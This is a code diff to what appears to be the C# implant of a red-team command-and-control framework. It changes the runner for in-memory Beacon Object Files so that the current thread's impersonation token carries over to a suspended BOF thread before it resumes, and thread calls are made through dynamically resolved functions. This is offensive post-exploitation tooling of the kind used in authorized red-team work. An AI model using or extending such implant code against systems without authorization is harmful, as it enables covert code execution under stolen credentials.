@@ -153,10 +153,29 @@ namespace Agent
             StringBuilder debug_output = new StringBuilder();
             int exitCode = 0;
             IntPtr hThread = IntPtr.Zero;
+            IntPtr hThreadToken = IntPtr.Zero;
 
             try
             {
-                object[] ctParams = new object[] { IntPtr.Zero, (uint)0, this.entry_point, IntPtr.Zero, (uint)0, IntPtr.Zero };
+                if (!NativeDeclarations.OpenThreadToken(
+                        NativeDeclarations.GetCurrentThread(),
+                        NativeDeclarations.TOKEN_IMPERSONATE,
+                        true,
+                        out hThreadToken))
+                {
+                    int tokenErr = Marshal.GetLastWin32Error();
+                    if (tokenErr != NativeDeclarations.ERROR_NO_TOKEN)
+                    {
+                        return new BofRunnerOutput
+                        {
+                            Output = $"Failed to open current thread impersonation token (Win32 error: {tokenErr})",
+                            ExitCode = -1
+                        };
+                    }
+                    hThreadToken = IntPtr.Zero;
+                }
+
+                object[] ctParams = new object[] { IntPtr.Zero, (uint)0, this.entry_point, IntPtr.Zero, NativeDeclarations.CREATE_SUSPENDED, IntPtr.Zero };
                 hThread = Generic.InvokeFunc<IntPtr>(Resolver.GetFunc("ct"), typeof(CtDelegate), ref ctParams);
 
                 if (hThread == IntPtr.Zero)
@@ -164,6 +183,28 @@ namespace Agent
                     return new BofRunnerOutput
                     {
                         Output = $"Failed to create BOF thread (Win32 error: {Marshal.GetLastWin32Error()})",
+                        ExitCode = -1
+                    };
+                }
+
+                if (hThreadToken != IntPtr.Zero && !NativeDeclarations.SetThreadToken(ref hThread, hThreadToken))
+                {
+                    int setErr = Marshal.GetLastWin32Error();
+                    NativeDeclarations.TerminateThread(hThread, 1);
+                    return new BofRunnerOutput
+                    {
+                        Output = $"Failed to apply impersonation token to BOF thread (Win32 error: {setErr})",
+                        ExitCode = -1
+                    };
+                }
+
+                if (NativeDeclarations.ResumeThread(hThread) == unchecked((uint)-1))
+                {
+                    int resumeErr = Marshal.GetLastWin32Error();
+                    NativeDeclarations.TerminateThread(hThread, 1);
+                    return new BofRunnerOutput
+                    {
+                        Output = $"Failed to resume BOF thread (Win32 error: {resumeErr})",
                         ExitCode = -1
                     };
                 }
@@ -228,6 +269,12 @@ namespace Agent
             }
             finally
             {
+                if (hThreadToken != IntPtr.Zero)
+                {
+                    object[] chTokenParams = { hThreadToken };
+                    Generic.InvokeFunc<bool>(Resolver.GetFunc("ch"), typeof(ChDelegate), ref chTokenParams);
+                }
+
                 if (hThread != IntPtr.Zero)
                 {
                     object[] chParams = { hThread };
